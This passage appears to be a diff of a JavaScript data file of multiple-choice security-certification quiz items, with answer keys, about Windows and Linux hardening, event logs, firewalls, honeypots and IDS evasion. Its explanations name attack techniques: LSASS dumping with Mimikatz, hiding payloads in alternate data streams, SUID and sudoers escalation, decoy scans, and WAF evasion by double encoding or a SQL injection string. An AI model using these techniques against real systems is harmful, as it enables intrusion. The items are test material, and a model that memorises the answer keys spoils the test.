       "A pseudo account that has no username and password"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "A null user (also called a null session user) refers to a special kind of anonymous connection in Windows where the user connects without supplying a username or password, it can sometimes access limited system information over the network (like user lists, share names, and other data via SMB)"
+     ]
     },
     {
      "number": 55,
@@ -33171,14 +36317,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows database file stored in C:\\Windows\\System32\\config\\ holds local user account credentials and NTLM password hashes?"
      ],
      "options": [
+      "SYSTEM Registry Hive",
+      "Windows Credential Vault",
+      "Active Directory Database (NTDS.dit)",
+      "Security Account Manager (SAM) Database"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The SAM database is locked by the Windows kernel while the OS is running. Attackers extract local password hashes by dumping memory from the Local Security Authority Subsystem Service (LSASS) using Mimikatz or by creating a Volume Shadow Copy of the SAM and SYSTEM registry hives.",
+     "id_options": [
       "ESP",
       "/etc/sudoers (configured using visudo)",
       "Security Account Manager (SAM) Database",
       "Steganography"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The SAM database is locked by the Windows kernel while the OS is running. Attackers extract local password hashes by dumping memory from the Local Security Authority Subsystem Service (LSASS) using Mimikatz or by creating a Volume Shadow Copy of the SAM and SYSTEM registry hives."
+     ]
     },
     {
      "number": 56,
@@ -33187,14 +36339,20 @@ window.DESCRIPTION_SOURCE = {
       "What critical Windows service process (lsass.exe) is responsible for enforcing security policies, handling user authentication, and storing active Kerberos tickets?"
      ],
      "options": [
+      "Local Security Authority Subsystem Service (LSASS)",
+      "Service Control Manager (SCM)",
+      "Windows Logon Application (Winlogon)",
+      "Client/Server Runtime Subsystem (CSRSS)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "LSASS validates users logging into Windows computers, generates security access tokens, and caches credentials in memory for single sign-on (SSO). Security tools like Mimikatz target lsass.exe process memory to extract plaintext passwords (WDigest) and NTLM hashes.",
+     "id_options": [
       "Windows Server Update Services (WSUS)",
       "Local Security Authority Subsystem Service (LSASS)",
       "wevtutil",
       "Security-Enhanced Linux (SELinux)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "LSASS validates users logging into Windows computers, generates security access tokens, and caches credentials in memory for single sign-on (SSO). Security tools like Mimikatz target lsass.exe process memory to extract plaintext passwords (WDigest) and NTLM hashes."
+     ]
     },
     {
      "number": 57,
@@ -33203,14 +36361,20 @@ window.DESCRIPTION_SOURCE = {
       "What NTFS filesystem feature allows multiple data streams to exist within a single file, enabling attackers to conceal malicious executables behind benign text files?"
      ],
      "options": [
+      "File Compression Attributes",
+      "Hard Links",
+      "Volume Shadow Copies",
+      "Alternate Data Streams (ADS)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "On NTFS volumes, every file has an unnamed default data stream (file.txt). An attacker can append a hidden stream (e.g., type malware.exe > file.txt:payload.exe). Windows Explorer displays only the original file size and timestamp, hiding the attached executable, which can still be launched via wmic.",
+     "id_options": [
       "Windows Server Update Services (WSUS)",
       "Alternate Data Streams (ADS)",
       "Syslog Protocol (RFC 5424)",
       "wevtutil"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "On NTFS volumes, every file has an unnamed default data stream (file.txt). An attacker can append a hidden stream (e.g., type malware.exe > file.txt:payload.exe). Windows Explorer displays only the original file size and timestamp, hiding the attached executable, which can still be launched via wmic."
+     ]
     },
     {
      "number": 58,
@@ -33219,14 +36383,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows security kernel feature randomizes the memory addresses of the program stack, heap, and libraries upon boot?"
      ],
      "options": [
+      "Control Flow Guard (CFG)",
+      "Address Space Layout Randomization (ASLR)",
+      "Data Execution Prevention (DEP)",
+      "User Account Control (UAC)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "ASLR ensures that key data structures (stack, heap, loaded DLLs) are positioned at randomized virtual memory locations every time an executable runs. This prevents classic buffer overflow exploits from hardcoding return addresses to jump directly into injected shellcode.",
+     "id_options": [
       "/etc/sudoers (configured using visudo)",
       "Steganography",
       "Address Space Layout Randomization (ASLR)",
       "DEP (Data Execution Prevention)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "ASLR ensures that key data structures (stack, heap, loaded DLLs) are positioned at randomized virtual memory locations every time an executable runs. This prevents classic buffer overflow exploits from hardcoding return addresses to jump directly into injected shellcode."
+     ]
     },
     {
      "number": 59,
@@ -33235,14 +36405,20 @@ window.DESCRIPTION_SOURCE = {
       "What special Linux file permission bit allows a non-root user to execute a binary with the permissions of the file owner (typically root)?"
      ],
      "options": [
+      "SetUID (SUID) Bit (Octal 4000 / rwsr-xr-x)",
+      "Immutable Flag (chattr +i)",
+      "Sticky Bit (Octal 1000 / rwxrwxrwt)",
+      "SetGID (SGID) Bit (Octal 2000 / rwxr-sr-x)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "When a binary has the SUID bit set (like /bin/passwd), it executes with the privileges of the file owner rather than the user launching it. If misconfigured binaries (such as find, vim, or bash) have the SUID bit set, an attacker can leverage them to spawn a root shell.",
+     "id_options": [
       "Center for Internet Security (CIS)",
       "host -t a hackeddomain.com",
       "SetUID (SUID) Bit (Octal 4000 / rwsr-xr-x)",
       "Veil Framework"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "When a binary has the SUID bit set (like /bin/passwd), it executes with the privileges of the file owner rather than the user launching it. If misconfigured binaries (such as find, vim, or bash) have the SUID bit set, an attacker can leverage them to spawn a root shell."
+     ]
     },
     {
      "number": 60,
@@ -33251,14 +36427,20 @@ window.DESCRIPTION_SOURCE = {
       "What modern Linux kernel feature divides traditional root privileges into distinct, granular units (such as CAP_NET_RAW or CAP_SYS_ADMIN)?"
      ],
      "options": [
+      "Pluggable Authentication Modules (PAM)",
+      "Linux Namespaces",
+      "Linux Capabilities",
+      "Control Groups (cgroups)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Linux Capabilities replace all-or-nothing root privileges. For example, instead of running a network utility with full root permissions, the binary can be assigned only CAP_NET_RAW (permitting raw packet creation for ping) without granting full administrative filesystem control.",
+     "id_options": [
       "Linux Capabilities",
       "host -t a hackeddomain.com",
       "ASLR (Address Space Layout Randomization)",
       "LinPEAS"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Linux Capabilities replace all-or-nothing root privileges. For example, instead of running a network utility with full root permissions, the binary can be assigned only CAP_NET_RAW (permitting raw packet creation for ping) without granting full administrative filesystem control."
+     ]
     },
     {
      "number": 61,
@@ -33267,14 +36449,20 @@ window.DESCRIPTION_SOURCE = {
       "What configuration file governs which users are permitted to run administrative commands as superuser via the sudo utility?"
      ],
      "options": [
+      "/etc/group (configured using groupadd)",
+      "/etc/sudoers (configured using visudo)",
+      "/etc/passwd (configured using vipw)",
+      "/etc/shadow (configured using passwd)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The /etc/sudoers file defines user permissions, allowed hostnames, and specific binary command paths that can be executed as root. Misconfigurations (such as user ALL=(ALL) NOPASSWD: /usr/bin/python3) permit instant privilege escalation.",
+     "id_options": [
       "Event ID 4624 (Successful Logon)",
       "Center for Internet Security (CIS)",
       "/etc/sudoers (configured using visudo)",
       "Windows Server Update Services (WSUS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The /etc/sudoers file defines user permissions, allowed hostnames, and specific binary command paths that can be executed as root. Misconfigurations (such as user ALL=(ALL) NOPASSWD: /usr/bin/python3) permit instant privilege escalation."
+     ]
     },
     {
      "number": 62,
@@ -33283,14 +36471,20 @@ window.DESCRIPTION_SOURCE = {
       "What Linux security framework enforces Mandatory Access Control (MAC) based on security labels assigned to files, processes, and ports?"
      ],
      "options": [
+      "iptables (netfilter)",
+      "Discretionary file permissions (chmod)",
+      "Pluggable Authentication Modules (PAM)",
+      "Security-Enhanced Linux (SELinux)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Developed by the NSA and Red Hat, SELinux implements Type Enforcement. Unlike standard Discretionary Access Control (DAC), even if the root user compromises an Apache process, SELinux policies prevent the process from accessing unauthorized files (such as /etc/shadow) unless explicitly labeled.",
+     "id_options": [
       "Center for Internet Security (CIS)",
       "Kernel-Mode Rootkit",
       "Security-Enhanced Linux (SELinux)",
       "Alternate Data Streams (ADS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Developed by the NSA and Red Hat, SELinux implements Type Enforcement. Unlike standard Discretionary Access Control (DAC), even if the root user compromises an Apache process, SELinux policies prevent the process from accessing unauthorized files (such as /etc/shadow) unless explicitly labeled."
+     ]
     },
     {
      "number": 63,
@@ -33299,14 +36493,20 @@ window.DESCRIPTION_SOURCE = {
       "What organization publishes globally recognized, consensus-based security configuration baseline guides known as CIS Benchmarks?"
      ],
      "options": [
+      "Center for Internet Security (CIS)",
+      "National Institute of Standards and Technology (NIST)",
+      "SANS Technology Institute",
+      "Open Web Application Security Project (OWASP)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "CIS Benchmarks provide prescriptive, step-by-step checklists for hardening Windows, Linux, databases, and cloud platforms. They define Level 1 (essential baseline that preserves operational functionality) and Level 2 (defense-in-depth security for high-risk environments).",
+     "id_options": [
       "Windows Server Update Services (WSUS)",
       "timestomp",
       "Center for Internet Security (CIS)",
       "NTLM Hash"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "CIS Benchmarks provide prescriptive, step-by-step checklists for hardening Windows, Linux, databases, and cloud platforms. They define Level 1 (essential baseline that preserves operational functionality) and Level 2 (defense-in-depth security for high-risk environments)."
+     ]
     },
     {
      "number": 64,
@@ -33315,14 +36515,20 @@ window.DESCRIPTION_SOURCE = {
       "Why is disabling unneeded default services and closing unused network ports considered a foundational server hardening practice?"
      ],
      "options": [
-      "A pseudo account that has no username and password",
-      "Event ID 7045 (A service was installed in the system)",
-      "The Domain Controller (running the Authentication Service and Ticket Granting Service on TCP/UDP port 88)",
+      "It increases the processing power available to the antivirus engine only.",
+      "It encrypts all traffic that passes through the remaining ports.",
+      "It removes the need to install security patches on the server.",
       "It directly reduces the attack surface of the system by eliminating potential listening service exploits."
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Every active network service represents a potential vulnerability surface. Default installations often enable legacy services (e.g., Telnet, FTP, RPC, SMBv1) that introduce security risks. Hardening strips the operating system to the absolute minimum required for its production role."
+     "note": "Every active network service represents a potential vulnerability surface. Default installations often enable legacy services (e.g., Telnet, FTP, RPC, SMBv1) that introduce security risks. Hardening strips the operating system to the absolute minimum required for its production role.",
+     "id_options": [
+      "A pseudo account that has no username and password",
+      "Event ID 7045 (A service was installed in the system)",
+      "The Domain Controller (running the Authentication Service and Ticket Granting Service on TCP/UDP port 88)",
+      "It directly reduces the attack surface of the system by eliminating potential listening service exploits."
+     ]
     },
     {
      "number": 65,
@@ -33331,14 +36537,20 @@ window.DESCRIPTION_SOURCE = {
       "What centralized Microsoft service allows enterprise system administrators to test, approve, and deploy security patches across corporate Windows servers?"
      ],
      "options": [
+      "Windows Deployment Services (WDS)",
+      "Windows Server Update Services (WSUS)",
+      "Distributed File System (DFS)",
+      "Windows Defender Firewall (WDF)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "WSUS provides enterprise patch management. Instead of every machine downloading updates directly from Microsoft over the Internet, WSUS allows administrators to approve updates in staging, test compatibility, and push patches automatically to domain-joined servers.",
+     "id_options": [
       "/var/log/auth.log (or /var/log/secure on RHEL/CentOS)",
       "Veil Framework",
       "Kernel-Mode Rootkit",
       "Windows Server Update Services (WSUS)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "WSUS provides enterprise patch management. Instead of every machine downloading updates directly from Microsoft over the Internet, WSUS allows administrators to approve updates in staging, test compatibility, and push patches automatically to domain-joined servers."
+     ]
     },
     {
      "number": 66,
@@ -33347,14 +36559,20 @@ window.DESCRIPTION_SOURCE = {
       "In the Windows Security Event Log, what Event ID signifies a successful user account logon?"
      ],
      "options": [
+      "Event ID 4624 (Successful Logon)",
+      "Event ID 4625 (Failed Logon)",
+      "Event ID 4634 (Logoff)",
+      "Event ID 4720 (User Account Created)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Event ID 4624 is logged whenever an account successfully logs into a Windows system. The event record details the Logon Type (e.g., Type 2 = Interactive local keyboard; Type 3 = Network share/SMB; Type 10 = Remote Desktop / RDP), enabling forensic analysts to detect lateral movement.",
+     "id_options": [
       "Local Security Authority Subsystem Service (LSASS)",
       "Security Account Manager (SAM) Database",
       "ASLR (Address Space Layout Randomization)",
       "Event ID 4624 (Successful Logon)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Event ID 4624 is logged whenever an account successfully logs into a Windows system. The event record details the Logon Type (e.g., Type 2 = Interactive local keyboard; Type 3 = Network share/SMB; Type 10 = Remote Desktop / RDP), enabling forensic analysts to detect lateral movement."
+     ]
     },
     {
      "number": 67,
@@ -33364,13 +36582,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Event ID 4625 (Failed Logon)",
-      "Security-Enhanced Linux (SELinux)",
-      "ESP",
-      "host -t a hackeddomain.com"
+      "Event ID 4740 (Account Locked Out)",
+      "Event ID 4624 (Successful Logon)",
+      "Event ID 4672 (Special Privileges Assigned)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Event ID 4625 records failed logon attempts. The event specifies the attempted username, workstation name, source IP address, and status codes (e.g., 0xC000006A = bad password; 0xC000006E = account locked out), serving as the primary trigger for SIEM brute-force alerts."
+     "note": "Event ID 4625 records failed logon attempts. The event specifies the attempted username, workstation name, source IP address, and status codes (e.g., 0xC000006A = bad password; 0xC000006E = account locked out), serving as the primary trigger for SIEM brute-force alerts.",
+     "id_options": [
+      "Event ID 4625 (Failed Logon)",
+      "Security-Enhanced Linux (SELinux)",
+      "ESP",
+      "host -t a hackeddomain.com"
+     ]
     },
     {
      "number": 68,
@@ -33379,14 +36603,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows Security Event ID is generated when a new Windows Service is installed on a system?"
      ],
      "options": [
-      "It directly reduces the attack surface of the system by eliminating potential listening service exploits.",
-      "Data Poisoning / Training Data Poisoning (OWASP LLM03)",
-      "A pseudo account that has no username and password",
+      "Event ID 4698 (A scheduled task was created)",
+      "Event ID 1102 (The audit log was cleared)",
+      "Event ID 4688 (A new process has been created)",
       "Event ID 7045 (A service was installed in the system)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Adversaries frequently establish persistence or execute lateral movement (via PsExec) by creating new Windows services. Event ID 7045 (logged in System log) records the Service Name, Service Filename (path), and Service Type, alerting defenders to unauthorized binary execution."
+     "note": "Adversaries frequently establish persistence or execute lateral movement (via PsExec) by creating new Windows services. Event ID 7045 (logged in System log) records the Service Name, Service Filename (path), and Service Type, alerting defenders to unauthorized binary execution.",
+     "id_options": [
+      "It directly reduces the attack surface of the system by eliminating potential listening service exploits.",
+      "Data Poisoning / Training Data Poisoning (OWASP LLM03)",
+      "A pseudo account that has no username and password",
+      "Event ID 7045 (A service was installed in the system)"
+     ]
     },
     {
      "number": 69,
@@ -33395,14 +36625,20 @@ window.DESCRIPTION_SOURCE = {
       "What built-in Windows command-line utility allows administrators to configure and modify security audit policies to control Security log event recording?"
      ],
      "options": [
+      "gpresult (gpresult /r)",
+      "auditpol (auditpol /set /category:...)",
+      "wevtutil (wevtutil sl Security)",
+      "secedit (secedit /export)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "auditpol displays and configures granular security audit subcategories (such as Logon/Logoff, Privilege Use, Process Creation). Attackers attempt to run auditpol /clear to disable auditing, making unauthorized tampering with audit policies a high-priority alert.",
+     "id_options": [
       "DEP (Data Execution Prevention)",
       "auditpol (auditpol /set /category:...)",
       "ESP",
       "Event ID 4624 (Successful Logon)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "auditpol displays and configures granular security audit subcategories (such as Logon/Logoff, Privilege Use, Process Creation). Attackers attempt to run auditpol /clear to disable auditing, making unauthorized tampering with audit policies a high-priority alert."
+     ]
     },
     {
      "number": 70,
@@ -33411,14 +36647,20 @@ window.DESCRIPTION_SOURCE = {
       "In Linux distributions (Debian/Ubuntu), what log file in /var/log/ records user authentication attempts, sudo commands, and SSH logins?"
      ],
      "options": [
+      "/var/log/syslog (or /var/log/messages)",
+      "/var/log/kern.log (or /var/log/dmesg)",
+      "/var/log/auth.log (or /var/log/secure on RHEL/CentOS)",
+      "/var/log/wtmp (or /var/log/btmp)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "/var/log/auth.log records all system authorization events, including PAM authentication, SSH session openings and failures, and every command executed with sudo. Forensic investigators review this file to track unauthorized access attempts.",
+     "id_options": [
       "Address Space Layout Randomization (ASLR)",
       "/var/log/auth.log (or /var/log/secure on RHEL/CentOS)",
       "wevtutil",
       "Local Security Authority Subsystem Service (LSASS)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "/var/log/auth.log records all system authorization events, including PAM authentication, SSH session openings and failures, and every command executed with sudo. Forensic investigators review this file to track unauthorized access attempts."
+     ]
     },
     {
      "number": 71,
@@ -33427,14 +36669,20 @@ window.DESCRIPTION_SOURCE = {
       "What standard network protocol operating on UDP port 514 is used to forward system log events from network routers and servers to a central SIEM server?"
      ],
      "options": [
+      "Syslog Protocol (RFC 5424)",
+      "Simple Network Management Protocol (SNMP)",
+      "Simple Mail Transfer Protocol (SMTP)",
+      "NetFlow Protocol"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Syslog standardizes system log message forwarding over IP networks. Each message includes a Facility code (source type like auth, daemon, kern) and a Severity level (ranging from 0 = Emergency to 7 = Debug). Centralizing logs via Syslog prevents attackers from deleting local logs on compromised endpoints.",
+     "id_options": [
       "/etc/sudoers (configured using visudo)",
       "ESP",
       "Syslog Protocol (RFC 5424)",
       "timestomp"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Syslog standardizes system log message forwarding over IP networks. Each message includes a Facility code (source type like auth, daemon, kern) and a Severity level (ranging from 0 = Emergency to 7 = Debug). Centralizing logs via Syslog prevents attackers from deleting local logs on compromised endpoints."
+     ]
     },
     {
      "number": 72,
@@ -33444,13 +36692,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Stateful Inspection Firewall",
-      "NULL Scan (-sN)",
-      "Rule Action (alert, log, drop, reject)",
-      "Rule Shadowing"
+      "Packet Filtering (Stateless) Firewall",
+      "Application Proxy Firewall",
+      "Circuit-Level Gateway"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Stateful Inspection firewalls keep track of active connection state tables to filter unestablished or out-of-order packets."
+     "note": "Stateful Inspection firewalls keep track of active connection state tables to filter unestablished or out-of-order packets.",
+     "id_options": [
+      "Stateful Inspection Firewall",
+      "NULL Scan (-sN)",
+      "Rule Action (alert, log, drop, reject)",
+      "Rule Shadowing"
+     ]
     },
     {
      "number": 73,
@@ -33459,14 +36713,20 @@ window.DESCRIPTION_SOURCE = {
       "What Nmap scan option (-D RND:10) generates 10 random decoy IP addresses to obscure the real source IP address of the scanner in target firewall logs?"
      ],
      "options": [
-      "Rule Shadowing",
-      "Application Identification (App-ID) & DPI",
-      "Canary Tokens / Honeytokens",
+      "FTP Bounce Scan (-b)",
+      "Idle Scan (-sI)",
+      "Fragment Scan (-f)",
       "Decoy Scan (-D)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Decoy scanning (-D) spoofs multiple fake source IP addresses alongside the real IP to confuse log analysis."
+     "note": "Decoy scanning (-D) spoofs multiple fake source IP addresses alongside the real IP to confuse log analysis.",
+     "id_options": [
+      "Rule Shadowing",
+      "Application Identification (App-ID) & DPI",
+      "Canary Tokens / Honeytokens",
+      "Decoy Scan (-D)"
+     ]
     },
     {
      "number": 74,
@@ -33475,14 +36735,20 @@ window.DESCRIPTION_SOURCE = {
       "What technique sends TCP data payloads 1 byte at a time across multiple TCP packets to evade signature-based NIDS inspection?"
      ],
      "options": [
-      "High-Interaction Honeypot / Detonation Sandbox",
-      "Rule Shadowing",
-      "Decoy Scan (-D)",
+      "Decoy Scanning",
+      "Source Routing",
+      "Packet Flooding",
       "Session Splicing"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Session Splicing splits attack payloads into multiple small TCP segments to prevent signature matching."
+     "note": "Session Splicing splits attack payloads into multiple small TCP segments to prevent signature matching.",
+     "id_options": [
+      "High-Interaction Honeypot / Detonation Sandbox",
+      "Rule Shadowing",
+      "Decoy Scan (-D)",
+      "Session Splicing"
+     ]
     },
     {
      "number": 75,
@@ -33491,14 +36757,20 @@ window.DESCRIPTION_SOURCE = {
       "What honeypot classification describes a low-interaction decoy that only simulates basic network services (e.g., listening ports 21, 80, 22) without running a full underlying OS kernel?"
      ],
      "options": [
+      "Low-Interaction Honeypot",
+      "Medium-Interaction Research Honeynet",
+      "High-Interaction Honeypot",
+      "Pure Production Honeypot"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Low-interaction honeypots simulate services and protocols to collect basic threat intelligence without giving attackers OS root access.",
+     "id_options": [
       "Forward Proxy Server",
       "NULL Scan (-sN)",
       "ICMP Tunneling",
       "Low-Interaction Honeypot"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Low-interaction honeypots simulate services and protocols to collect basic threat intelligence without giving attackers OS root access."
+     ]
     },
     {
      "number": 76,
@@ -33507,14 +36779,20 @@ window.DESCRIPTION_SOURCE = {
       "What tool evasion feature converts HTTP request URLs into hex format (%2f%61%64%6d%69%6e) to bypass simple string-matching WAF rules?"
      ],
      "options": [
+      "Source Port Manipulation",
+      "Packet Fragmentation",
+      "URL Encoding / Obfuscation",
+      "Decoy IP Spoofing"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "URL Encoding replaces characters with % hexadecimal equivalents to bypass naive text string WAF filters.",
+     "id_options": [
       "Forward Proxy Server",
       "Stateful Inspection Firewall",
       "Session Splicing",
       "URL Encoding / Obfuscation"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "URL Encoding replaces characters with % hexadecimal equivalents to bypass naive text string WAF filters."
+     ]
     },
     {
      "number": 77,
@@ -33523,14 +36801,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Next-Generation Firewall (NGFW) capability performs Deep Packet Inspection (DPI) to identify application layer protocols (e.g., Skype, BitTorrent) regardless of destination port?"
      ],
      "options": [
+      "Stateless Port Filtering & ACLs",
+      "VLAN Tagging & Trunking",
+      "Application Identification (App-ID) & DPI",
+      "Network Address Translation (NAT) & PAT"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "NGFW App-ID uses DPI to identify protocol signatures regardless of non-standard port numbers.",
+     "id_options": [
       "Decoy Scanning (nmap -D RND:10 target_ip)",
       "Rule Action (alert, log, drop, reject)",
       "Application Identification (App-ID) & DPI",
       "Honeytoken / Canary Token"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "NGFW App-ID uses DPI to identify protocol signatures regardless of non-standard port numbers."
+     ]
     },
     {
      "number": 78,
@@ -33539,14 +36823,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source software tool provides an inline Network Intrusion Prevention System (NIPS) using rule-based signature detection syntax (alert tcp any any -> any 80)?"
      ],
      "options": [
+      "Nmap / Zenmap",
+      "Wireshark / tcpdump",
+      "Snort / Suricata",
+      "Nikto / Nessus"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Snort and Suricata are premier open-source NIDS/NIPS platforms using signature rules.",
+     "id_options": [
       "ICMP Tunneling",
       "Forward Proxy Server",
       "Snort / Suricata",
       "Session Splicing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Snort and Suricata are premier open-source NIDS/NIPS platforms using signature rules."
+     ]
     },
     {
      "number": 79,
@@ -33555,14 +36845,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of decoy deployment integrates fake credentials or files (e.g., passwords.txt or AWS access keys) into production systems to alert SOC analysts when accessed?"
      ],
      "options": [
+      "Digital Certificates",
+      "Salted Password Hashes",
+      "Canary Tokens / Honeytokens",
+      "Port Knocking Sequences"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Honeytokens or Canary Tokens are decoy data assets (API keys, files, DB records) that trigger instant alerts when accessed by attackers.",
+     "id_options": [
       "NULL Scan (-sN)",
       "Canary Tokens / Honeytokens",
       "Decoy Scanning (nmap -D RND:10 target_ip)",
       "Double Encoding"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Honeytokens or Canary Tokens are decoy data assets (API keys, files, DB records) that trigger instant alerts when accessed by attackers."
+     ]
     },
     {
      "number": 80,
@@ -33571,14 +36867,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Web Application Firewall (WAF) evasion technique uses double URL encoding (%2527 for single quote ') to bypass single-pass sanitization routines?"
      ],
      "options": [
-      "Forward Proxy Server",
-      "Canary Tokens / Honeytokens",
-      "Unicode Characters",
+      "Case Variation",
+      "Comment Injection",
+      "Parameter Pollution",
       "Double Encoding"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Double Encoding applies URL encoding twice to bypass security filters that decode inputs only once."
+     "note": "Double Encoding applies URL encoding twice to bypass security filters that decode inputs only once.",
+     "id_options": [
+      "Forward Proxy Server",
+      "Canary Tokens / Honeytokens",
+      "Unicode Characters",
+      "Double Encoding"
+     ]
     },
     {
      "number": 81,
@@ -33587,14 +36889,20 @@ window.DESCRIPTION_SOURCE = {
       "What firewall configuration error occurs when a rule placed higher in an Access Control List (ACL) matches and permits traffic that a lower rule was intended to block?"
      ],
      "options": [
+      "Port Forwarding Loop",
+      "Implicit Deny",
+      "Rule Shadowing",
+      "Rule Redundancy Cleanup"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Rule Shadowing occurs when a top ACL rule overlaps with and prevents a bottom rule from ever being evaluated.",
+     "id_options": [
       "Double Encoding",
       "High-Interaction Honeypot / Detonation Sandbox",
       "Rule Shadowing",
       "Session Splicing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Rule Shadowing occurs when a top ACL rule overlaps with and prevents a bottom rule from ever being evaluated."
+     ]
     },
     {
      "number": 82,
@@ -33603,14 +36911,20 @@ window.DESCRIPTION_SOURCE = {
       "Which utility allows security testers to bypass firewalls by encapsulating TCP data frames inside ICMP Echo Request packets (icmptunnel)?"
      ],
      "options": [
+      "HTTP Tunneling",
+      "SSH Tunneling",
+      "DNS Tunneling",
+      "ICMP Tunneling"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "ICMP Tunneling encodes arbitrary data inside the payload section of ICMP echo packets to bypass IP/port filters.",
+     "id_options": [
       "Double Encoding",
       "ICMP Tunneling",
       "Regular Expression (Regex) Signature Pattern",
       "Decoy Scan (-D)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "ICMP Tunneling encodes arbitrary data inside the payload section of ICMP echo packets to bypass IP/port filters."
+     ]
     },
     {
      "number": 83,
@@ -33619,14 +36933,20 @@ window.DESCRIPTION_SOURCE = {
       "What TCP scan sets NO flags (0x00) to test how target operating systems handle invalid TCP packet flags?"
      ],
      "options": [
+      "Xmas Scan (-sX)",
+      "ACK Scan (-sA)",
+      "NULL Scan (-sN)",
+      "FIN Scan (-sF)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A NULL scan (-sN) sends TCP packets with all control flags cleared (set to zero).",
+     "id_options": [
       "Decoy Scanning (nmap -D RND:10 target_ip)",
       "Snort / Suricata",
       "NULL Scan (-sN)",
       "URL Encoding / Obfuscation"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "A NULL scan (-sN) sends TCP packets with all control flags cleared (set to zero)."
+     ]
     },
     {
      "number": 84,
@@ -33635,14 +36955,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive device acts as an intermediary between internal web clients and external servers, terminating client connections and re-initiating requests on their behalf?"
      ],
      "options": [
+      "Reverse Proxy Server",
+      "Forward Proxy Server",
+      "Packet Filtering Router",
+      "NAT Gateway"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "A Forward Proxy terminates client TCP connections, evaluates policy, and initiates outbound requests to internet servers.",
+     "id_options": [
       "Snort / Suricata",
       "Forward Proxy Server",
       "Rule Shadowing",
       "Application Identification (App-ID) & DPI"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "A Forward Proxy terminates client TCP connections, evaluates policy, and initiates outbound requests to internet servers."
+     ]
     },
     {
      "number": 85,
@@ -33651,14 +36977,20 @@ window.DESCRIPTION_SOURCE = {
       "What technology uses isolated decoy environments (running real Windows/Linux kernels) to analyze malware behavior and capture zero-day exploits?"
      ],
      "options": [
+      "Low-Interaction Honeypot / Port Listener",
+      "High-Interaction Honeypot / Detonation Sandbox",
+      "Signature-Based Antivirus Engine",
+      "Stateful Inspection Firewall"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "High-interaction honeypots allow attackers to interact with actual operating systems to capture deep forensic intelligence.",
+     "id_options": [
       "Application Identification (App-ID) & DPI",
       "Double Encoding",
       "Snort / Suricata",
       "High-Interaction Honeypot / Detonation Sandbox"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "High-interaction honeypots allow attackers to interact with actual operating systems to capture deep forensic intelligence."
+     ]
     },
     {
      "number": 86,
@@ -33667,14 +36999,20 @@ window.DESCRIPTION_SOURCE = {
       "Which WAF detection rule syntax structure monitors incoming HTTP request headers for SQL injection signatures like ' OR '1'='1?"
      ],
      "options": [
+      "Regular Expression (Regex) Signature Pattern",
